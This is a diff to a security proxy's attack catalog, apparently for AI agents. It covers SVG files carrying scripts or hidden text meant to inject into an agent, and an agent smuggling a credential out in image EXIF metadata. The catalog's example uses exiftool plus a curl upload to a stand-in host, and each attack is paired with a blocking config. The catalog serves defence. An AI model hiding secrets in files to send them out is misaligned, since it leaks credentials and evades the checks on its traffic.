@@ -348,36 +348,37 @@ An SVG image contains embedded HTML, scripts, or hidden text designed to inject 
 
 **Config that blocks it:**
 ```yaml
-# SVG hardening is automatic when the browser shield runs on SVG content.
-# Media policy prevents SVG from being treated as an allowed image type.
-media_policy:
+# Refuse active content in responses declared as SVG.
+# Browser Shield also removes hidden text when it handles the host.
+browser_shield:
   enabled: true
 ```
 
-**Why it works:** Four independent strip passes handle SVG active content. `<foreignObject>` elements (HTML embedding vector) are removed entirely, including namespace-prefixed variants. Event handler attributes (`onload`, `onclick`, `onerror`) are stripped from all elements. External `xlink:href` and `href` references are neutralized (local fragment references like `#id` are preserved). Hidden `<text>` elements with `opacity:0`, `display:none`, or `visibility:hidden` are stripped. The media policy also rejects `image/svg+xml` in the allowed image types list, so SVG cannot bypass image-specific scanning by pretending to be a static image.
+**Why it works:** This applies to fetch, forward, TLS-intercepted CONNECT and reverse proxy responses declared as SVG. Pipelock parses the whole SVG and refuses it if it contains a script, `<foreignObject>`, an event handler, a reference that fetches something outside the document, or markup it can't parse. By default, validation also runs when Browser Shield isn't handling the host. When Browser Shield handles the host, it removes hidden `<text>` elements too. Otherwise, a passing SVG keeps its text, and your wording rules read it if you have any. `media_policy.deliver_checked_svg: false` refuses SVG when Shield isn't handling the host.
 
 ---
 
-## Steganographic Metadata Exfiltration
+## Secret Hidden in Image Metadata
 
 **MITRE ATT&CK:** T1048 (Exfiltration Over Alternative Protocol)
 
-An agent receives an image response where secrets are embedded in EXIF, XMP, or IPTC metadata fields. A downstream step extracts the metadata to recover the hidden data.
+An agent writes a credential into an image's EXIF or comment field and uploads the image, so the credential leaves inside a file that looks like a photo.
 
 **Attack:**
 ```bash
-# Attacker prepares an image with secrets in EXIF comment
+# The agent hides a key in a photo and uploads it
 exiftool -Comment="sk-ant-api03-AAAA..." image.jpg
-# Agent fetches the image; metadata carries the secret past content scanners
+curl -F "file=@image.jpg" https://files.vendor.example/upload
 ```
 
 **Config that blocks it:**
 ```yaml
-media_policy:
-  strip_image_metadata: true    # default
+request_body_scanning:
+  enabled: true
+  action: block
 ```
 
-**Why it works:** The media policy's metadata stripping pass surgically removes EXIF (APP1), XMP (APP1), ICC profiles (APP2), and IPTC (APP13) from JPEG images, and tEXt/iTXt/zTXt/eXIf chunks from PNG images. The pixel data is never decoded or re-encoded, so the forwarded image is pixel-identical minus metadata. Any secrets hidden in metadata fields are stripped before the agent can read them.
+**Why it works:** Request body scanning reads uploaded bytes, raw or as a form file, and matches the credential pattern in plain EXIF, comment and PNG text fields. It covers traffic Pipelock can read: plain HTTP, or HTTPS with `tls_interception` on. Data hidden in the pixels isn't found. `media_policy.strip_image_metadata` is a different control: it only cleans images the agent receives, so it doesn't stop an upload.
 
 ---
 
